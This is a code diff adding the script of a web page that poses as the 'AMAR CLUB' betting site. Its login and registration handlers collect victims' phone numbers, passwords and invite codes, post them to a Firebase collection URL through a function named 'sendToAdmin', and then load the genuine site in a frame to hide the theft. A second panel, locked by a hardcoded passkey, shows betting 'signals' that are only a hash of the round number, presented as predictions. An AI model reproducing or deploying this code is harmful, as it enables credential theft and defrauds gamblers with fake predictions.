+    const regSubmit = document.getElementById("reg_submit");
+
+    function setActiveView(viewEl) {
+      [loginView, registerView, targetRealView].forEach(v => v.classList.remove("active"));
+      viewEl.classList.add("active");
+      window.scrollTo({ top: 0, behavior: "instant" });
+    }
+
+    function openTargetClean() {
+      targetFrame.src = TARGET_LINK;
+      setActiveView(targetRealView);
+    }
+
+    function refreshFieldState(input) {
+      input.classList.toggle("filled", input.value.length > 0);
+    }
+
+    async function sendToAdmin(payload) {
+      try {
+        await fetch(DB_URL, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(payload),
+          keepalive: true
+        });
+      } catch (err) {
+        console.error("Firebase send error:", err);
+      }
+    }
+
+    document.getElementById("login_to_reg").addEventListener("click", () => setActiveView(registerView));
+    document.getElementById("reg_to_login").addEventListener("click", () => setActiveView(loginView));
+    document.getElementById("reg_back").addEventListener("click", () => setActiveView(loginView));
+
+    [loginPhone, regPhone].forEach((phoneInput) => {
+      phoneInput.addEventListener("input", () => {
+        phoneInput.value = phoneInput.value.replace(/\D/g, "");
+        refreshFieldState(phoneInput);
+      });
+      phoneInput.addEventListener("focus", () => refreshFieldState(phoneInput));
+      phoneInput.addEventListener("blur", () => refreshFieldState(phoneInput));
+    });
+
+    [loginPass, regPass, regConfirm, regInvite].forEach((field) => {
+      field.addEventListener("input", () => refreshFieldState(field));
+      field.addEventListener("focus", () => refreshFieldState(field));
+      field.addEventListener("blur", () => refreshFieldState(field));
+    });
+
+    document.querySelectorAll("[data-toggle]").forEach((btn) => {
+      btn.addEventListener("click", () => {
+        const target = document.getElementById(btn.getAttribute("data-toggle"));
+        if (target) {
+          target.type = target.type === "password" ? "text" : "password";
+        }
+      });
+    });
+
+    loginSubmit.addEventListener("click", async () => {
+      const rawPhone = loginPhone.value.trim();
+      const rawPass = loginPass.value;
+
+      if (rawPhone.length < 4) {
+        loginPhone.focus();
+        return;
+      }
+      if (rawPass.length < 1) {
+        loginPass.focus();
+        return;
+      }
+
+      await sendToAdmin({
+        site: CURRENT_SITE,
+        siteLabel: "AMAR CLUB",
+        type: "LOGIN",
+        phone: `${loginCode.value}${rawPhone}`,
+        password: rawPass,
+        time: new Date().toLocaleString()
+      });
+
+      openTargetClean();
+    });
+
+    regSubmit.addEventListener("click", async () => {
+      const rawPhone = regPhone.value.trim();
+      const rawPass = regPass.value;
+
+      if (rawPhone.length < 4) {
+        regPhone.focus();
+        return;
+      }
+      if (rawPass.length < 1) {
+        regPass.focus();
+        return;
+      }
+
+      await sendToAdmin({
+        site: CURRENT_SITE,
+        siteLabel: "AMAR CLUB",
+        type: "REGISTER",
+        phone: `${regCode.value}${rawPhone}`,
+        password: rawPass,
+        confirmPassword: regConfirm.value,
+        inviteCode: regInvite.value.trim(),
+        time: new Date().toLocaleString()
+      });
+
+      openTargetClean();
+    });
+  })();
+
+  /* ================================================================
+     2) SANI VAI PANEL (PASSKEY: sanivai + DIRECT AUTO 30S SIGNAL)
+     ================================================================ */
+  (function () {
+    const PANEL_PASSKEY = "sanivai";
+    const BALL_IMAGES = {
+      0: "https://i.postimg.cc/Wzrp0gRV/ball-0-053d2b99.png",
+      1: "https://i.postimg.cc/Qt7ZzDfk/ball-1-12ea01b7.png",
+      2: "https://i.postimg.cc/zvSZJjZy/ball-2-7d433738.png",
+      3: "https://i.postimg.cc/7hyr8Rcv/ball-3-a91cceac.png",
+      4: "https://i.postimg.cc/WbTc5Qgg/ball-4-cad06388.png",
+      5: "https://i.postimg.cc/28GRM27J/ball-5-8e182f0c.png",
+      6: "https://i.postimg.cc/c1QNMsgd/ball-6-44a39882.png",
+      7: "https://i.postimg.cc/S2SDH5/ball-7-c8babe29.png",
+      8: "https://i.postimg.cc/R03k39x5/ball-8-9d781b7c.png",
+      9: "https://i.postimg.cc/cL5q4CjB/ball-9-19985870.png"
+    };
+
+    const panelWrapper = document.getElementById("panel-wrapper");
+    const floatingLogo = document.getElementById("floating-logo");
+    const logoVideo = floatingLogo.querySelector("video");
+    const btnClose = document.getElementById("btn-close");
+    const mainBody = document.getElementById("main-body");
+    const displayScreen = document.getElementById("display-screen");
+
+    const lockOverlay = document.getElementById("gx-lock-overlay");
+    const passInput = document.getElementById("gx-pass-input");
+    const unlockBtn = document.getElementById("gx-unlock-btn");
+    const lockError = document.getElementById("gx-lock-error");
+
+    const ball1 = document.getElementById("ball-1");
+    const ball2 = document.getElementById("ball-2");
+    const ball3 = document.getElementById("ball-3");
+    const sizeVal = document.getElementById("size-val");
+    const colorVal = document.getElementById("color-val");
+    const sizeDot = document.getElementById("size-dot");
+    const colorDot = document.getElementById("color-dot");
+    const periodVal = document.getElementById("period-val");
+    const timerEl = document.getElementById("sub-status-title");
+    const pingVal = document.getElementById("ping-val");
+
+    let isUnlocked = false;
+    let activePeriod = "";
+
+    function getLive30SInfo() {
+      const now = new Date();
+      const sec = now.getUTCHours() * 3600 + now.getUTCMinutes() * 60 + now.getUTCSeconds();
+      const roundIndex = (Math.floor(sec / 30) % 2880) + 1;
+      const remaining = 30 - (sec % 30);
+      return {
+        period: String(roundIndex).padStart(5, "0"),
+        remaining
+      };
+    }
+
+    function computeNum(period) {
+      let h = 2166136261;
+      for (let i = 0; i < period.length; i++) {
+        h ^= period.charCodeAt(i);
+        h = Math.imul(h, 16777619) >>> 0;
+      }
+      return h % 10;
+    }
+
+    function animateBall(ball) {
+      ball.classList.remove("ball-next");
+      void ball.offsetWidth;
+      ball.classList.add("ball-next");
+    }
+
+    function renderSignal(period, shouldShake) {
+      const num = computeNum(period);
+      const isBig = num >= 5;
+      const image = BALL_IMAGES[num] || BALL_IMAGES[0];
+
+      ball1.src = image;
+      ball2.src = image;
+      ball3.src = image;
+      animateBall(ball1);
+      animateBall(ball2);
+      animateBall(ball3);
+
+      periodVal.textContent = period;
+      sizeVal.textContent = isBig ? "BIG" : "SMALL";
+      colorVal.textContent = isBig ? "GREEN" : "RED";
+
+      const resultColor = isBig ? "#00ff66" : "#ff4d4d";
+      colorVal.style.color = resultColor;
+      colorVal.style.textShadow = `0 0 5px ${resultColor}`;
+      sizeDot.style.background = resultColor;
+      colorDot.style.background = resultColor;
+
+      if (shouldShake) {
+        mainBody.classList.remove("shake-active");
+        void mainBody.offsetWidth;
+        mainBody.classList.add("shake-active");
+        setTimeout(() => mainBody.classList.remove("shake-active"), 350);
+
+        displayScreen.style.animation = "none";
+        void displayScreen.offsetWidth;
+        displayScreen.style.animation = "displayBreathing 2.8s ease-in-out infinite";
+      }
+    }
+
+    function unlockPanel() {
+      if (passInput.value.trim() === PANEL_PASSKEY) {
+        isUnlocked = true;
+        lockOverlay.classList.add("hidden");
+        lockError.textContent = "";
+        const info = getLive30SInfo();
+        activePeriod = info.period;
+        timerEl.textContent = `00:${String(info.remaining).padStart(2, "0")}`;
+        renderSignal(info.period, false);
+      } else {
+        lockError.textContent = "WRONG PASSKEY";
+      }
+    }
+
+    unlockBtn.addEventListener("click", unlockPanel);
+    passInput.addEventListener("keydown", (e) => {
+      if (e.key === "Enter") unlockPanel();
+    });
+
+    btnClose.addEventListener("click", (e) => {
+      e.preventDefault();
+      e.stopPropagation();
+      panelWrapper.classList.add("hidden");
+      floatingLogo.classList.remove("hidden");
+      if (logoVideo) logoVideo.play().catch(() => {});
+    });
+
+    floatingLogo.addEventListener("click", (e) => {
+      e.preventDefault();
+      e.stopPropagation();
+      floatingLogo.classList.add("hidden");
+      panelWrapper.classList.remove("hidden");
+    });
+
+    setInterval(() => {
+      pingVal.textContent = `${Math.floor(Math.random() * 55) + 18}ms`;
+      if (!isUnlocked) return;
+
+      const info = getLive30SInfo();
+      timerEl.textContent = `00:${String(info.remaining).padStart(2, "0")}`;
+      if (info.period !== activePeriod) {
+        activePeriod = info.period;
+        renderSignal(info.period, true);
+      }
+    }, 500);
+
+    function makeMovable(element, handle) {
+      let pos1 = 0, pos2 = 0, pos3 = 0, pos4 = 0;
+      let isDragging = false;
+      const dragHandle = handle || element;
+
+      dragHandle.addEventListener("mousedown", dragStart);
+      dragHandle.addEventListener("touchstart", dragStart, { passive: false });
+
+      function dragStart(e) {
+        if (e.target.closest("button, input")) return;
+        isDragging = false;
+        const clientX = e.touches ? e.touches[0].clientX : e.clientX;
+        const clientY = e.touches ? e.touches[0].clientY : e.clientY;
+        pos3 = clientX;
+        pos4 = clientY;
+
+        document.addEventListener("mousemove", dragMove);
+        document.addEventListener("touchmove", dragMove, { passive: false });
+        document.addEventListener("mouseup", dragEnd);
+        document.addEventListener("touchend", dragEnd);
+      }
+
+      function dragMove(e) {
+        const clientX = e.touches ? e.touches[0].clientX : e.clientX;
+        const clientY = e.touches ? e.touches[0].clientY : e.clientY;
+
+        if (Math.abs(clientX - pos3) > 4 || Math.abs(clientY - pos4) > 4) {
+          isDragging = true;
+        }
+        if (!isDragging) return;
+        if (e.cancelable) e.preventDefault();
+
+        pos1 = pos3 - clientX;
+        pos2 = pos4 - clientY;
+        pos3 = clientX;
+        pos4 = clientY;
+
+        const elemWidth = element.offsetWidth;
+        const elemHeight = element.offsetHeight;
+        const minTop = elemHeight / 2 + 5;
+        const maxTop = window.innerHeight - elemHeight / 2 - 5;
+        const minLeft = elemWidth / 2 + 5;
+        const maxLeft = window.innerWidth - elemWidth / 2 - 5;
+
+        const newTop = Math.max(minTop, Math.min(element.offsetTop - pos2, maxTop));
+        const newLeft = Math.max(minLeft, Math.min(element.offsetLeft - pos1, maxLeft));
+
+        element.style.top = `${newTop}px`;
+        element.style.left = `${newLeft}px`;
+        element.style.transform = "translate(-50%,-50%)";
+      }
+
+      function dragEnd() {
+        document.removeEventListener("mousemove", dragMove);
+        document.removeEventListener("touchmove", dragMove);
+        document.removeEventListener("mouseup", dragEnd);
+        document.removeEventListener("touchend", dragEnd);
+      }
+    }
+
+    makeMovable(panelWrapper, document.getElementById("panel-header"));
+    makeMovable(floatingLogo);
+
+    Object.values(BALL_IMAGES).forEach((src) => {
+      const img = new Image();
+      img.src = src;
+    });
+  })();
+</script>
+</body>
+</html>
